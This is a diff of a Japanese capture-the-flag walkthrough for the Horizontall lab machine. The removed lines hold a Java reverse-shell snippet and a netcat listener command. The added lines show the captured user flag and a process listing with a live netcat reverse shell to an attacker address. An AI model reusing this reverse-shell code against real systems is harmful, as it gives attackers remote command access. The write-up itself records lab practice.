@@ -253,23 +253,6 @@ $ python3 exploit.py -d api-prod.horizontall.htb -jwt eyJhbGciOiJIUzI1NiIsInR5cC
 ```
 
 
-
-### Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-```
-
 ### 使いやすいシェルにする
 
 ```
@@ -277,18 +260,64 @@ python3 -c'import pty;pty.spawn("/bin/bash")'
 ```
 
 
+
 ## サーバ内を探索
+
+ユーザーのフラグを発見した。
+```text
+strapi@horizontall:~/myapi$ cd /home
+cd /home
+strapi@horizontall:/home$ ls
+ls
+developer
+strapi@horizontall:/home$ cd developer
+cd developer
+strapi@horizontall:/home/developer$ ls
+ls
+composer-setup.php  myproject  user.txt
+strapi@horizontall:/home/developer$ cat user.txt
+cat user.txt
+c8c51830340c4dda61c72826a28429a8
+```
+
+
+## 管理者権限を取得
 
 ```text
 strapi@horizontall:~/myapi$ id
 id
 uid=1001(strapi) gid=1001(strapi) groups=1001(strapi)
+
+
+strapi@horizontall:/home/developer$ ps aux
+ps aux
+USER        PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+strapi     1801  0.0  0.3  76648  7408 ?        Ss   Jan22   0:00 /lib/systemd/s
+strapi     1839  0.0  2.2 814696 46008 ?        Ssl  Jan22   0:05 PM2 v4.5.6: Go
+strapi     1850  0.3  4.2 922700 86116 ?        Ssl  Jan22   0:33 node /usr/bin/
+strapi     7027  0.0  2.0 804748 40476 ?        Sl   02:30   0:00 npm
+strapi     7045  0.0  0.0   4640   788 ?        S    02:30   0:00 sh -c strapi "
+strapi     7046  0.0  0.0   4640   104 ?        S    02:30   0:00 sh -c strapi "
+strapi     7049  0.0  0.0   6328   744 ?        S    02:30   0:00 cat /tmp/f
+strapi     7050  0.0  0.0   4640   792 ?        S    02:30   0:00 /bin/sh -i
+strapi     7051  0.0  0.1  15724  2260 ?        S    02:30   0:00 nc 10.10.14.3
+strapi     7070  0.0  0.4  38976  9576 ?        S    02:30   0:00 python3 -cimpo
+strapi     7071  0.0  0.2  21364  4912 pts/0    Ss   02:30   0:00 /bin/bash
+strapi     7185  0.0  0.0   6328   824 pts/0    S+   02:33   0:00 cat
+strapi     7186  0.1  2.0 805032 40528 ?        Sl   02:34   0:00 npm
+strapi     7204  0.0  0.0   4640   772 ?        S    02:34   0:00 sh -c strapi "
+strapi     7205  0.0  0.0   4640   104 ?        S    02:34   0:00 sh -c strapi "
+strapi     7208  0.0  0.0   6328   828 ?        S    02:34   0:00 cat /tmp/f
+strapi     7209  0.0  0.0   4640   784 ?        S    02:34   0:00 /bin/sh -i
+strapi     7210  0.0  0.1  15724  2244 ?        S    02:34   0:00 nc 10.10.14.3
+strapi     7314  0.0  0.4  38976  9848 ?        S    02:37   0:00 python3 -cimpo
+strapi     7315  0.0  0.2  21364  5068 pts/1    Ss   02:37   0:00 /bin/bash
+strapi     7373  0.0  0.1  36088  3232 pts/1    R+   02:39   0:00 ps aux
 ```
 
 
 
 
-## 管理者権限を取得
 
 ### WinPEAS
 #WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
